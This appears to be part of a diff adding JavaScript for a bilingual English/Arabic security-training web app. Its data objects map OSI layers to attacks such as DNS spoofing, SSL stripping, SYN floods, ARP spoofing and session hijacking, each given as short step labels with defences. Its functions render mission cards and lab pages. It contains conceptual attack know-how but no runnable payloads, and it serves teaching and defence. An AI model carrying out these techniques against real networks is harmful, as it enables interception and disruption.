+  {ar:{name:'انتحال DNS',steps:['تسأل الضحية خادم DNS عن عنوان البنك.','يسابق المهاجم الإجابة الحقيقية بإجابة مزوّرة.','تتصل الضحية بموقع المهاجم المقلَّد.','تُكتب بيانات الاعتماد في الصفحة المزيفة.'],result:'تصل الضحية إلى موقع بنك مزيف وتسلّم بيانات اعتمادها.',defend:'DNSSEC، و DNS عبر HTTPS/TLS، والتحقق من الشهادات، ومراقبة النطاقات المشابهة.'},name:'DNS spoofing',nodes:'VDA',steps:[[0,1,'Who is bank.example?',0,'The victim asks DNS for the bank\u2019s address.'],[2,0,'bank.example = 6.6.6.6 (fake, arrives first)',1,'The attacker races the real answer with a forged one.'],[0,2,'HTTPS to 6.6.6.6',1,'The victim connects to the attacker\u2019s look-alike site.'],[0,2,'username + password',1,'Credentials are typed into the fake page.']],result:'Victim lands on a fake bank site and hands over credentials.',defend:'DNSSEC, DNS over HTTPS/TLS, certificate validation, monitor for look-alike domains.'},
+  {ar:{name:'إغراق HTTP (هجوم DDoS على الطبقة 7)',steps:['تبدأ شبكة بوتات بإرسال الطلبات.','كل طلب يبدو مشروعاً لكنه يستهدف أكثر الصفحات استهلاكاً للموارد.','ينفق الخادم كل موارده على عمليات بحث مزيفة.','يتلقى العملاء الحقيقيون رسائل خطأ.'],result:'الموقع متوقف عن العمل للمستخدمين الحقيقيين.',defend:'تحديد المعدل عبر CDN و WAF، واكتشاف البوتات، والتخزين المؤقت، والتوسع التلقائي.'},name:'HTTP flood (L7 DDoS)',nodes:'BIS',steps:[[0,1,'10,000 bots',1,'A botnet starts sending requests.'],[1,2,'GET /search?q=random \u00d7 50,000/s',1,'Each request looks legitimate but hits the most expensive page.',6],[2,2,'CPU 100%  DB pool exhausted',1,'The server spends all its resources on fake searches.'],[2,1,'503 Service Unavailable',1,'Real customers get errors.']],result:'Website down for real users.',defend:'CDN and WAF rate limiting, bot detection, caching, autoscaling.'}]},
+{ar:{name:'العرض',pdu:'بيانات',what:'تترجم البيانات إلى صيغة يفهمها الطرفان: الترميز والضغط والتشفير.',dev:'منهيات TLS، موازنات الأحمال',analogy:'ترجمة الرسالة وإغلاقها داخل ظرف.'},n:6,name:'Presentation',pdu:'Data',what:'Translates data into a format both sides understand: encoding, compression and encryption.',proto:'TLS/SSL, JPEG, PNG, ASCII, UTF-8, JSON, XML',dev:'TLS terminators, load balancers',analogy:'Translating and sealing the letter in an envelope.',
+ atk:[
+  {ar:{name:'تجريد SSL',steps:['تكتب الضحية العنوان دون https://.','يتحدث المهاجم في المنتصف مع البنك الحقيقي عبر HTTPS.','لكنه يقدّم للضحية نسخة HTTP غير مشفّرة.','تسجّل الضحية الدخول عبر HTTP، فيقرأ المهاجم كل شيء.'],result:'خُفّضت الجلسة المشفّرة إلى نص واضح.',defend:'HSTS مع preload، وإعادة توجيه كل HTTP إلى HTTPS، وتوعية المستخدمين بعلامة القفل.'},name:'SSL stripping',nodes:'VAS',steps:[[0,1,'http://bank.example',0,'The victim types the address without https://.'],[1,2,'https://bank.example',0,'The attacker in the middle talks HTTPS to the real bank.'],[1,0,'http:// page (no padlock)',1,'But serves the victim a plain HTTP copy.'],[0,1,'password=Summer2026!',1,'The victim logs in over HTTP; the attacker reads everything.']],result:'Encrypted session downgraded to plain text.',defend:'HSTS with preload, redirect all HTTP to HTTPS, user awareness of the padlock.'},
+  {ar:{name:'خفض إصدار TLS',steps:['يعرض العميل إصدارات حديثة.','يعيد المهاجم كتابة العرض إلى إصدار قديم ومكسور.','يقبله خادم سيئ الإعداد.','يتيح التشفير الضعيف للمهاجم استعادة ملفات تعريف الارتباط.'],result:'فُكّ تشفير ملفات تعريف ارتباط الجلسة.',defend:'عطّل SSL 3.0 و TLS 1.0 و 1.1 والشيفرات الضعيفة، وادعم TLS_FALLBACK_SCSV.'},name:'TLS downgrade',nodes:'CAS',steps:[[0,1,'ClientHello: TLS 1.3, 1.2',0,'The client offers modern versions.'],[1,2,'ClientHello: SSL 3.0 only',1,'The attacker rewrites the offer to an old, broken version.'],[2,0,'ServerHello: SSL 3.0',1,'A misconfigured server accepts it.'],[1,1,'Decrypting via POODLE-style attack',1,'Weak crypto lets the attacker recover cookies.']],result:'Session cookies decrypted.',defend:'Disable SSL 3.0, TLS 1.0 and 1.1 and weak ciphers; support TLS_FALLBACK_SCSV.'},
+  {ar:{name:'ترميز الملفات الخبيثة',steps:['مرفق بريد إلكتروني يخفي نوعه الحقيقي.','يفتح المستخدم ما يبدو أنه مستند.','تعمل شيفرة مخفية وتتصل بخادم المهاجم.'],result:'تعمل البرمجية الخبيثة على محطة العمل.',defend:'أظهر امتدادات الملفات، وافحص المرفقات في بيئة معزولة، وامنع الملفات التنفيذية في البريد.'},name:'Malicious file encoding',nodes:'AVS',steps:[[0,1,'invoice.pdf.exe (icon looks like PDF)',1,'An email attachment hides its real type.'],[1,1,'Double-click',0,'The user opens what looks like a document.'],[1,2,'Beacon to C2 server',1,'Hidden code runs and calls home.']],result:'Malware runs on the workstation.',defend:'Show file extensions, sandbox attachments, block executables in email.'},
+  {ar:{name:'إلغاء التسلسل غير الآمن',steps:['يرسل المهاجم كائناً متسلسلاً مصمّماً بعناية.','يحوّل الخادم البايتات إلى كائنات مجدداً فتُنفَّذ الشيفرة.','يحصل المهاجم على سطر أوامر على الخادم.'],result:'تنفيذ شيفرة عن بُعد.',defend:'لا تُلغِ تسلسل بيانات غير موثوقة أبداً؛ استخدم JSON مع مخططات، ووقّع البيانات.'},name:'Unsafe deserialisation',nodes:'AS',steps:[[0,1,'Cookie: rO0ABXNyABFq\u2026 (Java object)',1,'The attacker sends a crafted serialised object.'],[1,1,'readObject() \u2192 gadget chain',1,'The server turns the bytes back into objects and code runs.'],[1,0,'Reverse shell opened',1,'The attacker gets a command line on the server.']],result:'Remote code execution.',defend:'Never deserialise untrusted data; use JSON with schemas, sign data.',lab:'a08'}]},
+{ar:{name:'الجلسة',pdu:'بيانات',what:'تفتح المحادثات بين تطبيقين وتحافظ عليها وتغلقها، وتتعقب هوية كل طرف عبر الطلبات.',proto:'ملفات تعريف ارتباط الجلسة، الرموز (tokens)، NetBIOS، RPC، جلسات SMB، SOCKS',dev:'خوادم التطبيقات، بوابات المصادقة',analogy:'تتبّع أي مكالمة هاتفية أنت فيها الآن.'},n:5,name:'Session',pdu:'Data',what:'Opens, keeps and closes conversations between two apps, and tracks who is who across requests.',proto:'Session cookies, tokens, NetBIOS, RPC, SMB sessions, SOCKS',dev:'Application servers, auth gateways',analogy:'Keeping track of which phone call you are on.',
+ atk:[
+  {ar:{name:'اختطاف الجلسة',steps:['الضحية مسجّلة الدخول، وكل طلب يحمل ملف تعريف ارتباط الجلسة.','يلتقط المهاجم ملف تعريف الارتباط.','يعيد المهاجم استخدام ملف تعريف الارتباط نفسه.','لا يستطيع الخادم التمييز بينهما.'],result:'المهاجم مسجّل الدخول باسم الضحية دون الحاجة إلى كلمة مرور.',defend:'ملفات تعريف ارتباط Secure و HttpOnly و SameSite، و TLS في كل مكان، وعمر قصير للجلسة، وربط الجلسات بمؤشرات الجهاز.'},name:'Session hijacking',nodes:'VAS',steps:[[0,2,'Cookie: session=7f3a9c',0,'The victim is logged in; every request carries a session cookie.'],[1,1,'Sniff or steal via XSS',1,'The attacker captures the cookie.'],[1,2,'Cookie: session=7f3a9c',1,'The attacker replays the same cookie.'],[2,1,'200 OK  Hello, victim',1,'The server cannot tell them apart.']],result:'Attacker is logged in as the victim, no password needed.',defend:'Secure + HttpOnly + SameSite cookies, TLS everywhere, short session lifetime, bind sessions to device signals.'},
+  {ar:{name:'تثبيت الجلسة',steps:['يرسل المهاجم رابطاً يحتوي على معرّف جلسة اختاره بنفسه.','تسجّل الضحية الدخول، ويحتفظ الخادم بالمعرّف نفسه.','يستخدم المهاجم المعرّف الذي يعرفه مسبقاً.'],result:'يتشارك المهاجم جلسة الضحية المسجّلة.',defend:'أصدر دائماً معرّف جلسة جديداً عند الدخول، وتجاهل المعرّفات القادمة من الروابط.'},name:'Session fixation',nodes:'AVS',steps:[[0,1,'Link: bank.example/?sid=ABC123',1,'The attacker sends a link with a session ID they chose.'],[1,2,'Login with sid=ABC123',0,'The victim logs in; the server keeps the same ID.'],[0,2,'Cookie: sid=ABC123',1,'The attacker uses the ID they already know.']],result:'Attacker shares the victim\u2019s logged-in session.',defend:'Always issue a new session ID at login; ignore IDs from URLs.'},
+  {ar:{name:'هجوم إعادة الإرسال',steps:['يُرسل طلب مشروع.','يسجّله المهاجم.','ويرسله مرة بعد مرة.','دون nonce أو طابع زمني يقبل الخادم كل نسخة.'],result:'نُقل 5,000 دولار بدلاً من 500 دولار.',defend:'قيم nonce، والطوابع الزمنية، والرموز لمرة واحدة، ومفاتيح عدم التكرار (idempotency keys).'},name:'Replay attack',nodes:'CAS',steps:[[0,2,'Transfer $500 (signed request)',0,'A legitimate request is sent.'],[1,1,'Captured',1,'The attacker records it.'],[1,2,'Same request \u00d7 10',1,'And sends it again and again.',4],[2,2,'10 transfers processed',1,'With no nonce or timestamp the server accepts every copy.']],result:'$5,000 moved instead of $500.',defend:'Nonces, timestamps, one-time tokens, idempotency keys.'},
+  {ar:{name:'ترحيل SMB',steps:['يحاول جهاز المستخدم المصادقة على مجلد مشترك.','يمرّر المهاجم تبادل NTLM نفسه إلى خادم آخر.','يقبل الخادم الآخر الدخول المُرحَّل.'],result:'يصل المهاجم إلى الخوادم باسم الضحية.',defend:'افرض توقيع SMB، وعطّل NTLM حيثما أمكن، واستخدم Kerberos.'},name:'SMB relay',nodes:'VAW',steps:[[0,1,'NTLM auth to \\\\fileserver',0,'A user\u2019s PC tries to authenticate to a share.'],[1,2,'Relays the same NTLM exchange',1,'The attacker forwards it to another server.'],[2,1,'Authenticated as the user',1,'The other server accepts the relayed login.']],result:'Attacker accesses servers as the victim.',defend:'Enforce SMB signing, disable NTLM where possible, use Kerberos.'}]},
+{ar:{name:'النقل',pdu:'مقطع (Segment)',what:'تقسّم البيانات إلى مقاطع وتوصلها بين المنافذ. بروتوكول TCP موثوق ومرتّب، و UDP سريع ويُرسل دون انتظار تأكيد.',proto:'TCP، UDP، QUIC، المنافذ 1\u201365535',dev:'الجدران النارية، موازنات الأحمال',analogy:'اختيار البريد المسجّل (TCP) أو البطاقة البريدية (UDP)، ورقم الشقة.'},n:4,name:'Transport',pdu:'Segment',what:'Splits data into segments and delivers them between ports. TCP is reliable and ordered; UDP is fast and fire-and-forget.',proto:'TCP, UDP, QUIC, ports 1\u201365535',dev:'Firewalls, load balancers',analogy:'Choosing registered mail (TCP) or a postcard (UDP), and which apartment number.',
+ atk:[
+  {ar:{name:'إغراق SYN',steps:['ترسل البوتات الخطوة الأولى من مصافحة TCP من عناوين مزيفة.','يردّ الخادم وينتظر إجابة لا تأتي أبداً.','تملأ الاتصالات نصف المفتوحة ذاكرة الخادم.'],result:'لا يستطيع الخادم قبول اتصالات جديدة.',defend:'SYN cookies، وتحديد المعدل، وخدمات تنقية DDoS، وحدود الاتصالات على الجدار الناري.'},name:'SYN flood',nodes:'BS',steps:[[0,1,'SYN \u00d7 100,000 (spoofed IPs)',1,'Bots send the first step of a TCP handshake from fake addresses.',6],[1,0,'SYN-ACK to nowhere',0,'The server replies and waits for an answer that never comes.'],[1,1,'Connection table full',1,'Half-open connections fill the server\u2019s memory.']],result:'Server cannot accept new connections.',defend:'SYN cookies, rate limits, DDoS scrubbing, firewall connection limits.'},
+  {ar:{name:'فحص المنافذ',steps:['يطرق المهاجم كل منفذ.','تردّ المنافذ المفتوحة.','الآن يعرف المهاجم ما الذي سيهاجمه.'],result:'رُسمت خريطة سطح الهجوم.',defend:'أغلق المنافذ غير المستخدمة، واستخدم قوائم السماح في الجدار الناري، وتنبيهات IDS عند الفحص.'},name:'Port scanning',nodes:'AS',steps:[[0,1,'SYN \u2192 ports 1\u20131024',1,'The attacker knocks on every port.',5],[1,0,'SYN-ACK on 22, 80, 443, 3389',0,'Open ports reply.'],[0,0,'RDP exposed on 3389!',1,'Now the attacker knows what to attack.']],result:'Attack surface mapped.',defend:'Close unused ports, firewall allow-lists, IDS alerts on scans.'},
+  {ar:{name:'حقن إعادة تعيين TCP',steps:['جهازان بينهما اتصال TCP حي.','يحقن المهاجم حزمة إعادة تعيين (RST).','يُغلق الطرفان الاتصال.'],result:'قطع الاتصالات عند الطلب.',defend:'TLS، والتحقق الصارم من أرقام التسلسل، و TCP-AO لجلسات التوجيه.'},name:'TCP reset injection',nodes:'CAS',steps:[[0,2,'Video call stream',0,'Two hosts have a live TCP connection.'],[1,2,'RST (forged sequence number)',1,'The attacker injects a reset packet.'],[2,2,'Connection dropped',1,'Both sides hang up.']],result:'Connections killed on demand.',defend:'TLS, strict sequence checking, TCP-AO for routing sessions.'},
+  {ar:{name:'تضخيم UDP',steps:['يرسل المهاجم استعلامات DNS صغيرة بعنوان الضحية.','ترسل خوادم DNS المفتوحة ردوداً ضخمة إلى الضحية.','يُغرق النطاق الترددي للضحية.'],result:'الضحية خارج الشبكة مقابل نطاق ترددي صغير من المهاجم.',defend:'أغلق خوادم DNS المفتوحة، وطبّق تصفية BCP 38، وحماية DDoS من مزوّد الخدمة.'},name:'UDP amplification',nodes:'ADV',steps:[[0,1,'60-byte query, source = victim IP',1,'The attacker sends small DNS queries with the victim\u2019s address.'],[1,2,'3,000-byte answers \u00d7 50x',1,'Open resolvers send huge replies to the victim.',6],[2,2,'Link saturated',1,'The victim\u2019s bandwidth is flooded.']],result:'Victim offline with only a small amount of attacker bandwidth.',defend:'Close open resolvers, BCP 38 filtering, upstream DDoS protection.'}]},
+{ar:{name:'الشبكة',pdu:'حزمة (Packet)',what:'تنقل الحزم بين الشبكات باستخدام عناوين IP، وتختار المسار.',dev:'الموجّهات (Routers)، مبدّلات الطبقة الثالثة',analogy:'عنوان الشارع وطرق البريد بين المدن.'},n:3,name:'Network',pdu:'Packet',what:'Moves packets between networks using IP addresses, and picks the route.',proto:'IPv4, IPv6, ICMP, IPsec, BGP, OSPF',dev:'Routers, layer 3 switches',analogy:'The street address and the postal routes between cities.',
+ atk:[
+  {ar:{name:'انتحال IP',steps:['يزوّر المهاجم عنوان المصدر لجهاز موثوق.','لا ينظر الموجّه إلا إلى الوجهة.','تنخدع قوائم السماح المبنية على عناوين IP.'],result:'تم تجاوز قاعدة الجدار الناري.',defend:'تصفية الدخول والخروج (BCP 38)، ولا تثق بعنوان IP وحده أبداً، واستخدم المصادقة.'},name:'IP spoofing',nodes:'ARS',steps:[[0,1,'src=10.0.0.5 (trusted) actually 203.0.113.9',1,'The attacker forges the source address of a trusted host.'],[1,2,'Forwarded',0,'The router only looks at the destination.'],[2,2,'Trusted rule allows it',1,'IP-based allow-lists are fooled.']],result:'Firewall rule bypassed.',defend:'Ingress/egress filtering (BCP 38), never trust IP alone, use authentication.'},
+  {ar:{name:'إغراق ICMP / هجوم Smurf',steps:['يرسل المهاجم ping إلى شبكة كاملة منتحلاً صفة الضحية.','يردّ كل جهاز على الضحية في الوقت نفسه.','تغرق الضحية في حزم ICMP.'],result:'شبكة الضحية غير قابلة للاستخدام.',defend:'امنع البث الموجّه، وحدّد معدل ICMP.'},name:'ICMP flood / Smurf',nodes:'ARV',steps:[[0,1,'Ping broadcast, source = victim',1,'The attacker pings a whole network, pretending to be the victim.'],[1,2,'Echo replies \u00d7 every host',1,'Every host replies to the victim at once.',6],[2,2,'Overwhelmed',1,'The victim drowns in ICMP.']],result:'Victim network unusable.',defend:'Block directed broadcasts, rate-limit ICMP.'},
+  {ar:{name:'اختطاف مسارات BGP',steps:['تدّعي شبكة مارقة أنها تملك نطاق IP يخص جهة أخرى.','يصدّق الجيران ذلك وينشرون المسار.','تتدفق الحركة المخصصة للبنك إلى المهاجم.'],result:'اعتراض الحركة أو إسقاطها على مستوى الإنترنت.',defend:'التحقق من أصل المسار عبر RPKI، ومرشحات البادئات، ومراقبة المسارات.'},name:'BGP route hijack',nodes:'AIS',steps:[[0,1,'Announce 198.51.100.0/24 (not ours)',1,'A rogue network claims it owns someone else\u2019s IP range.'],[1,1,'Routers update tables',0,'Neighbours believe it and spread the route.'],[1,0,'Traffic for bank rerouted',1,'Traffic meant for the bank flows to the attacker.']],result:'Traffic intercepted or black-holed at internet scale.',defend:'RPKI route origin validation, prefix filters, route monitoring.'},
+  {ar:{name:'Ping of death / التجزئة',steps:['يرسل المهاجم حزمة على أجزاء.','تتداخل الأجزاء أو تتجاوز 65,535 بايت.','ينهار نظام غير محدَّث أثناء إعادة تجميعها.'],result:'انهيار الجهاز المستهدف.',defend:'حدّث مكدسات IP، وأسقط الأجزاء المشوّهة عند الحافة.'},name:'Ping of death / fragmentation',nodes:'AS',steps:[[0,1,'Fragment 1 of oversized packet',1,'The attacker sends a packet in pieces.'],[0,1,'Fragment 2 (overlapping)',1,'The pieces overlap or exceed 65,535 bytes.'],[1,1,'Reassembly crash',1,'An unpatched stack crashes rebuilding it.']],result:'Target host crashes.',defend:'Patch IP stacks, drop malformed fragments at the edge.'}]},
+{ar:{name:'ربط البيانات',pdu:'إطار (Frame)',what:'تنقل الإطارات بين الأجهزة على الشبكة المحلية نفسها باستخدام عناوين MAC.',dev:'المبدّلات (Switches)، الجسور، نقاط وصول Wi-Fi',analogy:'إيصال الرسالة إلى الباب الصحيح في المبنى نفسه.'},n:2,name:'Data link',pdu:'Frame',what:'Moves frames between devices on the same local network using MAC addresses.',proto:'Ethernet, Wi-Fi (802.11), ARP, VLAN (802.1Q), STP, PPP',dev:'Switches, bridges, Wi-Fi access points',analogy:'Delivering the letter to the right door in the same building.',
+ atk:[
+  {ar:{name:'انتحال ARP (رجل في المنتصف)',steps:['يخبر المهاجم الضحية أنه البوابة.','ويخبر البوابة أنه الضحية.','تمر حركة الضحية الآن عبر المهاجم.','يقرؤها المهاجم أو يغيّرها ثم يمرّرها.'],result:'يجلس المهاجم في منتصف كل اتصال.',defend:'فحص ARP الديناميكي (DAI)، و DHCP snooping، و ARP ثابت للبوابات، والتشفير.'},name:'ARP spoofing (MITM)',nodes:'VAG',steps:[[1,0,'ARP: 10.0.0.1 is at AA:AA (attacker)',1,'The attacker tells the victim it is the gateway.'],[1,2,'ARP: 10.0.0.23 is at AA:AA',1,'And tells the gateway it is the victim.'],[0,1,'All traffic to internet',1,'The victim\u2019s traffic now flows through the attacker.'],[1,2,'Forwarded after reading',1,'The attacker reads or changes it, then passes it on.']],result:'Attacker sits in the middle of every connection.',defend:'Dynamic ARP Inspection, DHCP snooping, static ARP for gateways, encryption.'},
+  {ar:{name:'إغراق MAC',steps:['يغرق المهاجم المبدّل بعناوين MAC عشوائية.','ينسى المبدّل أماكن الأجهزة الحقيقية.','يعمل كموزّع (hub) ويرسل الحركة إلى كل مكان.','يرى المهاجم إطارات الآخرين.'],result:'يتحول المبدّل إلى موزّع وتنكشف الحركة.',defend:'أمن المنافذ (تحديد عدد عناوين MAC لكل منفذ)، و 802.1X.'},name:'MAC flooding',nodes:'AWV',steps:[[0,1,'Frames from 160,000 fake MACs',1,'The attacker floods the switch with random MAC addresses.',6],[1,1,'CAM table full',1,'The switch forgets where real devices are.'],[1,2,'Fails open, broadcasts every frame',1,'It acts like a hub and sends traffic everywhere.'],[1,0,'Copy of victim traffic',1,'The attacker sees other people\u2019s frames.']],result:'Switch turns into a hub; traffic exposed.',defend:'Port security (limit MACs per port), 802.1X.'},
+  {ar:{name:'القفز بين شبكات VLAN',steps:['يضع المهاجم وسمَي 802.1Q على الإطار.','يزيل المبدّل الأول أحد الوسمين.','يحمله الوسم الداخلي إلى شبكة VLAN لا يُفترض أن يصل إليها.'],result:'تم تجاوز تقسيم الشبكة.',defend:'عطّل الربط التلقائي (DTP)، واستخدم VLAN أصلية غير مستخدمة، وقلّص الروابط (trunks).'},name:'VLAN hopping',nodes:'AWS',steps:[[0,1,'Frame with two 802.1Q tags',1,'The attacker double-tags a frame.'],[1,1,'Strips outer tag (native VLAN)',0,'The first switch removes one tag.'],[1,2,'Delivered to VLAN 20 (servers)',1,'The inner tag carries it into a VLAN it should not reach.']],result:'Network segmentation bypassed.',defend:'Disable auto trunking (DTP), unused native VLAN, prune trunks.'},
+  {ar:{name:'التوأم الشرير لشبكة Wi-Fi',steps:['يبث المهاجم اسم الشبكة نفسه بإشارة أقوى.','ينضم جهاز الضحية تلقائياً.','تطلب بوابة مزيفة البريد الإلكتروني وكلمة المرور.'],result:'التُقطت حركة الضحية وبيانات اعتمادها.',defend:'WPA3-Enterprise، ونظام كشف التسلل اللاسلكي، و VPN على شبكات Wi-Fi العامة.'},name:'Evil twin Wi-Fi',nodes:'VAP',steps:[[1,0,'Beacon: "CoffeeShop_WiFi" (stronger)',1,'The attacker broadcasts the same network name with a stronger signal.'],[0,1,'Connects to fake AP',1,'The victim\u2019s device joins automatically.'],[0,1,'Captive portal login',1,'A fake portal asks for email and password.']],result:'Victim\u2019s traffic and credentials captured.',defend:'WPA3-Enterprise, wireless IDS, VPN on public Wi-Fi.'}]},
+{ar:{name:'المادية',pdu:'بتات (Bits)',what:'الإشارة الفعلية: جهد كهربائي على النحاس، وضوء في الألياف، وموجات راديو في الهواء.',proto:'كابلات Ethernet، الألياف، الراديو، USB، طبقة Bluetooth المادية',dev:'الكابلات، الموزّعات (Hubs)، المكرّرات، بطاقات الشبكة، الهوائيات',analogy:'الطريق والشاحنة التي تحمل الرسالة.'},n:1,name:'Physical',pdu:'Bits',what:'The actual signal: voltage on copper, light in fibre, radio waves in the air.',proto:'Ethernet cabling, fibre, radio, USB, Bluetooth PHY',dev:'Cables, hubs, repeaters, NICs, antennas',analogy:'The road and the truck carrying the letter.',
+ atk:[
+  {ar:{name:'التنصّت على الأسلاك',steps:['تتدفق البيانات عبر كابل.','أداة تنصّت مخفية تنسخ الإشارة دون قطعها.','الحركة غير المشفّرة مقروءة بالكامل.'],result:'تنصّت صامت لا يمكن اكتشافه.',defend:'شفّر كل شيء أثناء النقل، وأمّن مسارات الكابلات وغرف التوصيل.'},name:'Wiretapping',nodes:'CTS',steps:[[0,2,'0110 1001 0111\u2026',0,'Data flows down a cable.'],[1,1,'Passive tap clamps on',1,'A hidden tap copies the signal without breaking it.'],[1,1,'Recording every bit',1,'Unencrypted traffic is fully readable.']],result:'Silent, undetectable eavesdropping.',defend:'Encrypt everything in transit, lock cable runs and wiring closets.'},
+  {ar:{name:'التشويش اللاسلكي',steps:['يبث جهاز تشويش ضوضاء على تردد Wi-Fi.','لا تستطيع الأجهزة سماع نقطة الوصول.','تتوقف كاميرات المراقبة اللاسلكية عن التسجيل.'],result:'الشبكة اللاسلكية والأجهزة خارج الخدمة.',defend:'بديل سلكي للأنظمة الحرجة، ومراقبة الطيف الترددي.'},name:'Radio jamming',nodes:'APV',steps:[[0,1,'Noise on 2.4 GHz',1,'A jammer blasts noise on the Wi-Fi frequency.',6],[1,2,'Signal lost',1,'Devices cannot hear the access point.'],[2,2,'Cameras and sensors offline',1,'Wireless security cameras stop recording.']],result:'Wireless network and devices knocked offline.',defend:'Wired backup for critical systems, spectrum monitoring.'},
+  {ar:{name:'جهاز USB خبيث',steps:['يترك المهاجم وحدة USB عليها ملصق مغرٍ.','تعمل كلوحة مفاتيح وتكتب الأوامر أسرع من الإنسان.','تتصل البرمجية الخبيثة بالمهاجم.'],result:'اختُرقت محطة العمل في ثوانٍ.',defend:'امنع أجهزة USB غير المعروفة، ودرّب المستخدمين، واستخدم EDR.'},name:'Rogue USB device',nodes:'AVS',steps:[[0,1,'USB stick in car park: "Salaries 2026"',1,'An attacker leaves a labelled USB drive.'],[1,1,'Plugged in, acts as keyboard',1,'It types commands faster than a human.'],[1,2,'Opens remote access',1,'Malware connects out to the attacker.']],result:'Workstation compromised in seconds.',defend:'Block unknown USB devices, user training, EDR.'},
+  {ar:{name:'قطع الكابل / التخريب',steps:['يتصل المكتب بمركز البيانات.','يحفر أحدهم أو يقطع الكابل.','يتوقف كل شيء على ذلك المسار.'],result:'انقطاع حتى يتم الإصلاح المادي.',defend:'مسارات احتياطية بطرق متنوعة، والتحكم في الوصول المادي، وكاميرات المراقبة.'},name:'Cable cut / sabotage',nodes:'CTS',steps:[[0,2,'Traffic normal',0,'The office connects to the data centre.'],[1,1,'Fibre cut',1,'Someone digs through or cuts the cable.'],[0,0,'Link down',1,'Everything on that path stops.']],result:'Outage until physical repair.',defend:'Redundant paths with diverse routes, physical access control, CCTV.'}]}
+];
+const ENCAP=[['Eth header (MAC)',2,'ترويسة Ethernet (MAC)'],['IP header',3,'ترويسة IP'],['TCP header (ports)',4,'ترويسة TCP (المنافذ)'],['Session ID',5,'معرّف الجلسة'],['TLS / encoding',6,'TLS / الترميز'],['GET /login',7,'GET /login'],['FCS',2,'FCS']];
+
+/* ---------- render home ---------- */
+function renderGrid(){
+ $('mgrid').innerHTML=MISSIONS.map(m=>`<a class="mcard" href="#${m.id}"><span class="code">${m.code}</span><h3>${loc(m,'name')}</h3><p>${loc(m,'tag')}</p><div class="row"><span class="chip">${tr('Live lab','مختبر حي')}</span><span class="chip ${done[m.id]?'done':''}">${done[m.id]?tr('Breached \u2713','تم الاختراق \u2713'):tr('Not started','لم تبدأ')}</span></div></a>`).join('');
+ drawOrbit();
+}
+function drawOrbit(){
+ const s=$('orbit'),cx=300,cy=270;let h=`<defs><radialGradient id="pl" cx="38%" cy="35%" r="70%"><stop offset="0" stop-color="#5b9dff"/><stop offset=".55" stop-color="#0b3d91"/><stop offset="1" stop-color="#020a22"/></radialGradient><radialGradient id="gl" r="50%"><stop offset=".6" stop-color="#2b6cff" stop-opacity=".35"/><stop offset="1" stop-color="#2b6cff" stop-opacity="0"/></radialGradient></defs>`;
+ h+=`<circle cx="${cx}" cy="${cy}" r="130" fill="url(#gl)"/>`;
+ h+=`<ellipse cx="${cx}" cy="${cy}" rx="270" ry="110" fill="none" stroke="#24366a" stroke-width="1.5" stroke-dasharray="4 6" transform="rotate(-14 ${cx} ${cy})"/><ellipse cx="${cx}" cy="${cy}" rx="190" ry="200" fill="none" stroke="#24366a" stroke-width="1.5" stroke-dasharray="4 6" transform="rotate(30 ${cx} ${cy})"/>`;
+ h+=`<circle cx="${cx}" cy="${cy}" r="92" fill="url(#pl)"/><path d="M${cx-60} ${cy-40}q30-20 55 0t50 10M${cx-75} ${cy+10}q40 18 70 2t70 6M${cx-45} ${cy+52}q30 12 70 -4" stroke="#7fb0ff" stroke-opacity=".35" stroke-width="2" fill="none"/>`;
+ h+=`<text x="${cx}" y="${cy+6}" text-anchor="middle" font-size="18">${tr('Your network','شبكتك')}</text>`;
+ MISSIONS.forEach((m,i)=>{const a=(i/10)*Math.PI*2-Math.PI/2;const rx=i%2?255:205,ry=i%2?215:195;const x=cx+Math.cos(a)*rx,y=cy+Math.sin(a)*ry*0.95;const d=done[m.id];
+  h+=`<g class="sat" tabindex="0" role="link" aria-label="${m.code} ${esc(loc(m,'name'))}" data-id="${m.id}"><line x1="${cx}" y1="${cy}" x2="${x}" y2="${y}" stroke="${d?'#6ee7b7':'#fc3d21'}" stroke-opacity=".18"/><circle class="body" cx="${x}" cy="${y}" r="27" fill="${d?'#0f3b2e':'#101d40'}" stroke="${d?'#6ee7b7':'#fc3d21'}" stroke-width="2"/><rect x="${x-44}" y="${y-4}" width="14" height="8" fill="#2b5fc4"/><rect x="${x+30}" y="${y-4}" width="14" height="8" fill="#2b5fc4"/><text x="${x}" y="${y+5}" text-anchor="middle" font-size="14">${m.code}</text></g>`});
+ s.innerHTML=h;
+ s.querySelectorAll('.sat').forEach(g=>{g.onclick=()=>location.hash=g.dataset.id;g.onkeydown=e=>{if(e.key==='Enter'||e.key===' '){e.preventDefault();location.hash=g.dataset.id}}});
+}
+function renderMini(){
+$('mini7').innerHTML=LAYERS.map(l=>`<a href="#osi" data-l="${l.n}">${l.n} \u00b7 ${loc(l,'name')}<span>${l.atk.map(a=>loc(a,'name')).slice(0,2).join(tr(', ','، '))}\u2026</span></a>`).join('');
+$('mini7').querySelectorAll('a').forEach(a=>a.onclick=()=>{osiL=+a.dataset.l;osiA=0});
+}
+
+/* ---------- lab page ---------- */
+function renderLab(m){
+ cur=m;const i=MISSIONS.indexOf(m),prev=MISSIONS[i-1],next=MISSIONS[i+1];
+ const ar=LANG==='ar',back=ar?'\u2192':'\u2190',fwd=ar?'\u2190':'\u2192';
+ $('lab').innerHTML=`<div class="crumb"><a href="#home">${tr('Missions','المهام')}</a><span>/</span><span>${m.code}</span>${done[m.id]?`<span class="chip done">${tr('Breached \u2713','تم الاختراق \u2713')}</span>`:''}</div>
+ <div class="labhead"><div class="big">${m.code}</div><div class="t"><h1>${loc(m,'name')}</h1><p>${loc(m,'lead')}</p></div></div>
+ <div class="labgrid"><div class="card"><h3>${tr('How the attack works','كيف يعمل الهجوم')}</h3><ol class="steps">${loc(m,'how').map(s=>`<li>${s}</li>`).join('')}</ol><div class="obj"><b>${tr('Mission:','المهمة:')}</b> ${loc(m,'goal')}</div></div>
+ <div class="stage" id="stage"></div></div>
+ <div class="after"><div class="card def" id="defcard"><h3>${tr('How to stop it','كيف توقفه')}</h3><ul>${loc(m,'def').map(s=>`<li>${s}</li>`).join('')}</ul></div><div class="card soc"><h3>${tr('What the SOC should watch for','ما يجب أن يراقبه مركز العمليات الأمنية (SOC)')}</h3><ul>${loc(m,'soc').map(s=>`<li>${s}</li>`).join('')}</ul></div></div>
+ <div class="pn">${prev?`<a class="btn" href="#${prev.id}">${back} ${prev.code} ${loc(prev,'name')}</a>`:'<span></span>'}${next?`<a class="btn blue" href="#${next.id}">${next.code} ${loc(next,'name')} ${fwd}</a>`:`<a class="btn blue" href="#osi">${tr('OSI model','نموذج OSI')} ${fwd}</a>`}</div>`;
+ m.build($('stage'));
+}
+
